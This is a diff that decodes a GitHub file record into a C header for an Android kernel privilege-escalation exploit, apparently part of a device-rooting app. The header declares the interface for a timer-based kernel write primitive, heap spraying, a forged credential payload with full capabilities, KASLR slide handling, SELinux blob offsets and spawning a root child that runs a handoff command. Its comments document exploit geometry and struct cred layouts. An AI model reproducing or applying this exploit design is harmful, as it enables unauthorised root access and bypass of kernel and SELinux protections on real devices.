@@ -1,1 +1,94 @@
-{"name":"posix_timer_core.h","path":"src/core/route/posix_timer_core.h","sha":"ea43f8bc7a4ff51749ef00e7df04f2964d3d8fe8","size":4182,"url":"https://api.github.com/repos/berkedel/ghostlock-app/contents/src/core/route/posix_timer_core.h?ref=vivo-iQOO12-I2220","html_url":"https://github.com/berkedel/ghostlock-app/blob/vivo-iQOO12-I2220/src/core/route/posix_timer_core.h","git_url":"https://api.github.com/repos/berkedel/ghostlock-app/git/blobs/ea43f8bc7a4ff51749ef00e7df04f2964d3d8fe8","download_url":"https://raw.githubusercontent.com/berkedel/ghostlock-app/vivo-iQOO12-I2220/src/core/route/posix_timer_core.h","type":"file","content":"I2lmbmRlZiBMU1BSSVZJTEVHRV9QT1NJWF9USU1FUl9DT1JFX0gKI2RlZmlu\nZSBMU1BSSVZJTEVHRV9QT1NJWF9USU1FUl9DT1JFX0gKCi8qCiAqIENWRS0y\nMDI2LTk4MjYwIHdyaXRlIHByaW1pdGl2ZSwgcG9ydGVkIGZyb20gdGhlIHN0\nYW5kYWxvbmUgY2hhaW4KICogKE5vdGhpbmczXzYuNi4xMjdfSmFpbGJyZWFr\nIHJlc2VhcmNoL2N2ZS0yMDI2LTk4MjYwL3pqbnNfbm90aGluZy90aW1lci5j\nKS4KICoKICogVGhpcyB1bml0IG93bnMgdGhlIHRyaWdnZXIsIHRoZSBvcmRl\nci0xIHNwcmF5IGFuZCB0aGUgZmFrZS1jcmVkZW50aWFsCiAqIHBheWxvYWQu\nIEl0IGlzIGEgcG9ydGVkIHVwc3RyZWFtIHByaW1pdGl2ZTogdGhlIHN0YXRl\nbWVudCBvcmRlciBhbmQgdGhlCiAqIGNvbnN0YW50IGdlb21ldHJ5IGFyZSBw\ncmVzZXJ2ZWQ7IG9ubHkgdGhlIGRldmljZSBmYWN0cyBhbmQgdGhlIGNoaWxk\nCiAqIHByb3RvY29sIGFyZSBwYXJhbWV0ZXJzLiBUaGUgcm91dGUgcG9saWN5\nIHdyYXBzIGl0LCBhbmQgdGhlIGJhY2tlbmQgb3ducwogKiB0aGUgVzEvVzIv\nVzMgc2VxdWVuY2UuCiAqCiAqIEEgcGxhbnQgbGVhdmVzIGEgc3RhbGUgdGlt\nZXJxdWV1ZSBub2RlOyByZWFwaW5nIGl0IGNhbiBwYW5pYyB0aGUga2VybmVs\nLgogKiBFdmVyeSBwcm9jZXNzIHRoYXQgdXNlZCB0aGlzIHVuaXQgbXVzdCBl\nbmQgd2l0aG91dCByZWFwaW5nIHRoYXQgbm9kZSwgb3IKICogcmVib290LiBg\ncHRpbWVyX3NldHVwYCBtYXkgcnVuIG9uY2UgcGVyIHByb2Nlc3MuCiAqLwoK\nI2luY2x1ZGUgPHN0ZGludC5oPgojaW5jbHVkZSA8c3lzL3R5cGVzLmg+Cgoj\naWZkZWYgX19jcGx1c3BsdXMKZXh0ZXJuICJDIiB7CiNlbmRpZgoKc3RydWN0\nIHB0aW1lcl9jb25maWcgewogICAgdWludDY0X3QgdGltZXJfc2l0ZV9sb3cy\nMTsgICAgLyogbG93IDIxIGJpdHMgb2YgdGhlIGRvX3RpbWVyX2NyZWF0ZSBz\naXRlICovCiAgICB1aW50NjRfdCB0aW1lcl9zaXRlX3N0YXRpYzsgICAvKiBm\ndWxsIGxpbmstdGltZSBhZGRyZXNzIG9mIHRoYXQgc2l0ZSAqLwogICAgdWlu\ndDMyX3QgdGltZXJfYWxsb2Nfc2l6ZTsgICAgLyogcG9zaXhfdGltZXIgc2xh\nYiBieXRlcyAqLwogICAgdWludDMyX3QgY3JlZF9yZXFfc2l6ZTsgICAgICAg\nLyogY3JlZF9qYXIgcmVxdWVzdCBieXRlcyAqLwogICAgdWludDMyX3QgY3Jl\nZF9hbGxvY19zaXplOyAgICAgLyogY3JlZF9qYXIgYnl0ZXNfYWxsb2MgKi8K\nICAgIHVpbnQzMl90IHRhc2tfYWxsb2Nfc2l6ZTsgICAgIC8qIHRhc2tfc3Ry\ndWN0IGJ5dGVzX2FsbG9jICovCiAgICB1aW50NjRfdCBjb3B5X3Byb2Nlc3Nf\nbG93MjE7ICAvKiBsb3cgYml0cyBvZiB0aGUgY29weV9wcm9jZXNzIHNpdGUg\nKi8KICAgIHVpbnQ2NF90IHNsaWRlOyAgICAgICAgICAgICAgIC8qIEtBU0xS\nIHNsaWRlIChydW50aW1lIC0gaW1hZ2UgYWRkcmVzcykgKi8KICAgIHVpbnQ2\nNF90IGltYWdlX2Jhc2U7ICAgICAgICAgIC8qIEtJTUFHRV9URVhUX0JBU0Ug\nKi8KICAgIHVpbnQ2NF90IHJvb3RfdXNlcl9vZmY7ICAgICAgIC8qIGltYWdl\nLXJlbGF0aXZlIHN5bWJvbCBvZmZzZXRzICovCiAgICB1aW50NjRfdCBpbml0\nX3VzZXJfbnNfb2ZmOwogICAgdWludDY0X3QgaW5pdF91Y291bnRzX29mZjsK\nICAgIHVpbnQ2NF90IGluaXRfZ3JvdXBzX29mZjsKICAgIHVpbnQ2NF90IGZ1\nbGxjYXA7ICAgICAgICAgICAgIC8qIGNhcGFiaWxpdHkgd29yZCBjb3BpZWQg\naW50byB0aGUgZmFrZSBjcmVkICovCiAgICAvKiBGYWtlLWNyZWQgZmllbGQg\nb2Zmc2V0cyBpbnNpZGUgc3RydWN0IGNyZWQgKHByb2ZpbGUtZHJpdmVuOiA2\nLjEKICAgICAqIGF0b21pY190IHVzYWdlIHB1dHMgY2FwcyBhdCAweDI4L3Nl\nY3VyaXR5IGF0IDB4Nzg7IDYuNiBhdG9taWNfbG9uZ190CiAgICAgKiB1c2Fn\nZSBzaGlmdHMgYm90aCBieSA4KS4gIHVpZCBhbHNvIGFuY2hvcnMgdGhlIHBv\nc3QtcGxhbnQgdWlkL2V1aWQKICAgICAqIHJlcGFpciB3cml0ZXMuICovCiAg\nICB1aW50NjRfdCBjcmVkX3VpZF9vZmY7CiAgICB1aW50NjRfdCBjcmVkX2Nh\ncHNfb2ZmOwogICAgdWludDY0X3QgY3JlZF9zZWN1cml0eV9vZmY7CiAgICB1\naW50NjRfdCBjcmVkX3VzZXJfb2ZmOwogICAgdWludDY0X3QgY3JlZF91c2Vy\nX25zX29mZjsKICAgIHVpbnQ2NF90IGNyZWRfdWNvdW50c19vZmY7CiAgICB1\naW50NjRfdCBjcmVkX2dyb3Vwc19vZmY7CiAgICB1aW50NjRfdCBmYWtlX3Rz\nZWNfb2ZmOyAgICAgICAvKiBpbi1wYWdlIGdhcCBob3N0aW5nIHRoZSBmYWtl\nIHRhc2tfc2VjdXJpdHlfc3RydWN0ICovCiAgICB1aW50NjRfdCBzZWxpbnV4\nX2Jsb2Jfb2ZmOyAgICAvKiBvc2lkL3NpZCAoMCkgb3Igc2lkL2V4ZWNfc2lk\nICg0KSBpbnNpZGUgdHNlYyAqLwogICAgdWludDY0X3Qgc3lzX2V4aXRfdHBf\nZnVuY3Nfb2ZmOyAvKiBfX3RyYWNlcG9pbnRfc3lzX2V4aXQuZnVuY3M7IDAg\nPSBubyB2ciBndWFyZCAqLwogICAgaW50MzJfdCBjcHU7ICAgICAgICAgICAg\nICAgICAgLyogdHJpZ2dlciBDUFUgKHByb2ZpbGUgcmVjb21tZW5kZWRfbWFp\nbl9jcHUpICovCn07CgovKiBQaW4sIGVuYWJsZSB0cmFjZSBldmVudHMsIGRp\nc2NvdmVyIHBlci1ib290IGlkcywgY2FsaWJyYXRlIHRoZSBsaW5lYXItbWFw\nCiAqIGJhc2UsIHByZWZpbGwgdGltZXJzIGFuZCBvcGVuIHRoZSBzcHJheSBw\nb29sLiBSZXR1cm5zIDAgb24gc3VjY2Vzcy4gKi8KaW50IHB0aW1lcl9zZXR1\ncChjb25zdCBzdHJ1Y3QgcHRpbWVyX2NvbmZpZyAqY29uZmlnKTsKCi8qIE9u\nZSB3cml0ZS4gYGZha2VgIHNlbGVjdHMgdGhlIGZha2UtY3JlZGVudGlhbCBw\nYXlsb2FkICh0YXJnZXQgbXVzdCBiZQogKiB0YXNrLT5jcmVkKTsgb3RoZXJ3\naXNlIHRoZSB3cml0ZSBzdG9yZXMgemVyby4gVGFyZ2V0IGlzIGEgZGlyZWN0\nLW1hcAogKiBhZGRyZXNzLiBSZXR1cm5zIDAgYWZ0ZXIgdGhlIHdyaXRlIGxh\nbmRlZC4gKi8KaW50IHB0aW1lcl93cml0ZShjb25zdCBzdHJ1Y3QgcHRpbWVy\nX2NvbmZpZyAqY29uZmlnLCB1aW50NjRfdCB0YXJnZXQsIGludCBmYWtlKTsK\nCi8qIEtBU0xSIHNsaWRlIG1lYXN1cmVkIGJ5IHNldHVwIChydW50aW1lIHNp\ndGUgLSBwcm9maWxlIHN0YXRpYyBzaXRlKS4gKi8KdWludDY0X3QgcHRpbWVy\nX3NsaWRlKHZvaWQpOwoKLyogRm9yayBhIGtlZXBlciB0aGF0IGluaGVyaXRz\nIHRoZSBzcHJheSBzb2NrZXRzL3RyYWNlIGZkcyBhbmQgbmV2ZXIgZXhpdHMs\nCiAqIHNvIHRoZSByZWNsYWltZWQgcGFnZXMgY2Fubm90IGJlIGZyZWVkIGJ5\nIHRoZSBleHBsb2l0IHByb2Nlc3MgZXhpdGluZy4KICogUmV0dXJucyAwIGFm\ndGVyIHRoZSBrZWVwZXIgd2FzIHN0YXJ0ZWQuICovCmludCBwdGltZXJfcmV0\nYWluX3BhZ2VzKHZvaWQpOwoKLyogVHJ1ZSBhZnRlciB0aGUgb25lIHByb2Nl\nc3Mtd2lkZSBzZXR1cCBjb21wbGV0ZWQuICovCmludCBwdGltZXJfcmVhZHko\ndm9pZCk7CgovKiBGb3JrK2V4ZWMgdGhlIGV4cGxvaXQgY2hpbGQsIHRyYWNl\nIGl0cyBleGVjIGNyZWQgYWxsb2NhdGlvbiBhbmQgdGhlIHBhcmVudCdzCiAq\nIGNvcHlfcHJvY2VzcyB0YXNrIGFsbG9jYXRpb24uIE9uIHN1Y2Nlc3MgcmVj\nZWl2ZXMgdGhlIGNoaWxkIHBpZCwgaXRzIHRhc2sKICogYWRkcmVzcywgdGhl\nIGV4ZWMgY3JlZCBhZGRyZXNzIGFuZCB0aGUgcGFyZW50LXNpZGUgY21kL3Vp\nZCBwaXBlIGVuZHMuICovCmludCBwdGltZXJfc3Bhd25fY2hpbGQoY29uc3Qg\nc3RydWN0IHB0aW1lcl9jb25maWcgKmNvbmZpZywKICAgICAgICAgICAgICAg\nICAgICAgICBjb25zdCBjaGFyICpoYW5kb2ZmX2NvbW1hbmQsIHBpZF90ICpw\naWQsIHVpbnQ2NF90ICp0YXNrLAogICAgICAgICAgICAgICAgICAgICAgIHVp\nbnQ2NF90ICpjcmVkLCBpbnQgKmNtZF93cml0ZSwgaW50ICp1aWRfcmVhZCk7\nCgovKiBDaGlsZCBzaWRlOiBjYWxsZWQgZnJvbSBtYWluKCkgYWZ0ZXIgZXhl\nYyB3aGVuIHRoZSBlbnZpcm9ubWVudCBtYXJrZXIgaXMKICogcHJlc2VudC4g\nV2FpdHMgZm9yICdDJyAodWlkIHJlcG9ydCksICdGJyAoc2VjY29tcCBwcm9i\nZSksICdHJy8nWCcgKGV4ZWMgdGhlCiAqIGJhY2tlbmQtcHJlcGFyZWQgaGFu\nZG9mZiBjb21tYW5kKS4gTmV2ZXIgcmV0dXJucy4gKi8Kdm9pZCBwdGltZXJf\nY2hpbGRfbWFpbihjb25zdCBjaGFyICpoYW5kb2ZmX2NvbW1hbmQsIGludCBj\ncHUpOwoKI2lmZGVmIF9fY3BsdXNwbHVzCn0KI2VuZGlmCgojZW5kaWYK\n","encoding":"base64","_links":{"self":"https://api.github.com/repos/berkedel/ghostlock-app/contents/src/core/route/posix_timer_core.h?ref=vivo-iQOO12-I2220","git":"https://api.github.com/repos/berkedel/ghostlock-app/git/blobs/ea43f8bc7a4ff51749ef00e7df04f2964d3d8fe8","html":"https://github.com/berkedel/ghostlock-app/blob/vivo-iQOO12-I2220/src/core/route/posix_timer_core.h"}}
+#ifndef LSPRIVILEGE_POSIX_TIMER_CORE_H
+#define LSPRIVILEGE_POSIX_TIMER_CORE_H
+
+/*
+ * CVE-2026-98260 write primitive, ported from the standalone chain
+ * (Nothing3_6.6.127_Jailbreak research/cve-2026-98260/zjns_nothing/timer.c).
+ *
+ * This unit owns the trigger, the order-1 spray and the fake-credential
+ * payload. It is a ported upstream primitive: the statement order and the
+ * constant geometry are preserved; only the device facts and the child
+ * protocol are parameters. The route policy wraps it, and the backend owns
+ * the W1/W2/W3 sequence.
+ *
+ * A plant leaves a stale timerqueue node; reaping it can panic the kernel.
+ * Every process that used this unit must end without reaping that node, or
+ * reboot. `ptimer_setup` may run once per process.
+ */
+
+#include <stdint.h>
+#include <sys/types.h>
+
+#ifdef __cplusplus
+extern "C" {
+#endif
+
+struct ptimer_config {
+    uint64_t timer_site_low21;    /* low 21 bits of the do_timer_create site */
+    uint64_t timer_site_static;   /* full link-time address of that site */
+    uint32_t timer_alloc_size;    /* posix_timer slab bytes */
+    uint32_t cred_req_size;       /* cred_jar request bytes */
+    uint32_t cred_alloc_size;     /* cred_jar bytes_alloc */
+    uint32_t task_alloc_size;     /* task_struct bytes_alloc */
+    uint64_t copy_process_low21;  /* low bits of the copy_process site */
+    uint64_t slide;               /* KASLR slide (runtime - image address) */
+    uint64_t image_base;          /* KIMAGE_TEXT_BASE */
+    uint64_t root_user_off;       /* image-relative symbol offsets */
+    uint64_t init_user_ns_off;
+    uint64_t init_ucounts_off;
+    uint64_t init_groups_off;
+    uint64_t fullcap;             /* capability word copied into the fake cred */
+    /* Fake-cred field offsets inside struct cred (profile-driven: 6.1
+     * atomic_t usage puts caps at 0x28/security at 0x78; 6.6 atomic_long_t
+     * usage shifts both by 8).  uid also anchors the post-plant uid/euid
+     * repair writes. */
+    uint64_t cred_uid_off;
+    uint64_t cred_caps_off;
+    uint64_t cred_security_off;
+    uint64_t cred_user_off;
+    uint64_t cred_user_ns_off;
+    uint64_t cred_ucounts_off;
+    uint64_t cred_groups_off;
+    uint64_t fake_tsec_off;       /* in-page gap hosting the fake task_security_struct */
+    uint64_t selinux_blob_off;    /* osid/sid (0) or sid/exec_sid (4) inside tsec */
+    uint64_t sys_exit_tp_funcs_off; /* __tracepoint_sys_exit.funcs; 0 = no vr guard */
+    int32_t cpu;                  /* trigger CPU (profile recommended_main_cpu) */
+};
+
+/* Pin, enable trace events, discover per-boot ids, calibrate the linear-map
+ * base, prefill timers and open the spray pool. Returns 0 on success. */
+int ptimer_setup(const struct ptimer_config *config);
+
+/* One write. `fake` selects the fake-credential payload (target must be
+ * task->cred); otherwise the write stores zero. Target is a direct-map
+ * address. Returns 0 after the write landed. */
+int ptimer_write(const struct ptimer_config *config, uint64_t target, int fake);
+
+/* KASLR slide measured by setup (runtime site - profile static site). */
+uint64_t ptimer_slide(void);
+
+/* Fork a keeper that inherits the spray sockets/trace fds and never exits,
+ * so the reclaimed pages cannot be freed by the exploit process exiting.
+ * Returns 0 after the keeper was started. */
+int ptimer_retain_pages(void);
+
+/* True after the one process-wide setup completed. */
+int ptimer_ready(void);
+
+/* Fork+exec the exploit child, trace its exec cred allocation and the parent's
+ * copy_process task allocation. On success receives the child pid, its task
+ * address, the exec cred address and the parent-side cmd/uid pipe ends. */
+int ptimer_spawn_child(const struct ptimer_config *config,
+                       const char *handoff_command, pid_t *pid, uint64_t *task,
+                       uint64_t *cred, int *cmd_write, int *uid_read);
+
+/* Child side: called from main() after exec when the environment marker is
+ * present. Waits for 'C' (uid report), 'F' (seccomp probe), 'G'/'X' (exec the
+ * backend-prepared handoff command). Never returns. */
+void ptimer_child_main(const char *handoff_command, int cpu);
+
+#ifdef __cplusplus
+}
+#endif
+
+#endif
